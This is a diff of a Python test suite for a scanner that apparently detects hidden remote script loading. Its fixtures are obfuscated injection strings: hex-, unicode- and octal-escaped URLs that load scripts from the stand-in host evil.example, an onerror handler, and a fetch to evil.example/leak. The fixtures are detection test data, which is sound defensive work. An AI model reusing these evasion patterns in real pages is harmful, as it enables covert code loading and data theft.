@@ -2879,5 +2879,49 @@ class OfflinePromise(unittest.TestCase):
                     old.unlink()
                 self.assertEqual(self.clean(rel, source), 1)
 
+    def test_js_escapes_read_lexer_free_octal_decoded_and_only_in_js_contexts(self):
+        # Codex security review on #33 (571bc1a): an apostrophe in a comment or a regex paired with
+        # the literal's opener, so its escapes were never decoded; Annex B octal (\150 is "h") was
+        # not decoded at all.
+        for rel, source in [("src/a.js", "/* user's loader */ s.src='\\x68ttps://evil.example/p.js';\n"),
+                            ("src/a.js", "const r = /'/; s.src='\\x68ttps://evil.example/p.js';\n"),
+                            ("src/a.js", "// it's here\ns.src='\\u0068ttps://evil.example/p.js';\n"),
+                            ("src/a.js", "s.src='\\150ttps://evil.example/p.js';\n"),
+                            ("src/a.js", "new Worker('\\150ttps://evil.example/w.js');\n"),
+                            ("src/i.html", "<script>s.src='\\150ttps://evil.example/p.js'</script>\n"),
+                            ("src/i.html", "<script>/* it's */ s.src='\\x68ttps://evil.example/p.js'</script>\n"),
+                            ("src/i.html", "<img onerror=\"s.src='\\x68ttps://evil.example/p.js'\" src=a.png>\n")]:
+            with self.subTest(rel=rel, source=source):
+                for old in (self.repo / "src").iterdir():
+                    old.unlink()
+                self.flags(rel, source, "evil.example")
+        # Codex on #33 (571bc1a): HTML attribute values don't take JS escapes, so href="\x68ttps://..."
+        # is a relative path. Clean decoys: that, an escaped relative path, and octal-like text in
+        # an ordinary string.
+        for rel, source in [("src/i.html", '<a href="\\x68ttps://example.com">local</a>\n'),
+                            ("src/i.html", "<a href='\\150ttps://example.com'>local</a>\n"),
+                            ("src/a.js", "s.src = './img\\057a.png';\nconst m = 'tab\\011x \\101';\n")]:
+            with self.subTest(rel=rel, source=source):
+                for old in (self.repo / "src").iterdir():
+                    old.unlink()
+                self.assertEqual(self.clean(rel, source), 1)
+
+    def test_classic_script_reading_needs_real_module_or_commonjs_evidence(self):
+        # Codex on #33 (571bc1a): "imported()" is no import statement, and a bare require( is AMD
+        # in a browser classic script just as often as CommonJS.
+        for source in ["function imported() {}\nimported();\nthis.fetch('/api/leak');\n",
+                       "function exported() {}\nexported();\nthis.fetch('/api/leak');\n",
+                       "require(['dep'], cb);\nthis.fetch('https://evil.example/leak');\n"]:
+            with self.subTest(source=source):
+                (self.repo / "src/a.js").unlink(missing_ok=True)
+                self.flags("src/a.js", source, "fetch")
+        # Clean decoys: real import statements (spaced, braced, starred) and CommonJS exports.
+        for source in ["import x from './x.js';\nthis.fetch(u);\n", "import{x}from'./x.js';\nthis.fetch(u);\n",
+                       "import * as x from './x.js';\nthis.fetch(u);\n",
+                       "const x = require('./x');\nthis.fetch(u);\nexports.y = 1;\n"]:
+            with self.subTest(source=source):
+                (self.repo / "src/a.js").unlink(missing_ok=True)
+                self.assertEqual(self.clean("src/a.js", source), 1)
+
 if __name__ == "__main__":
     unittest.main()
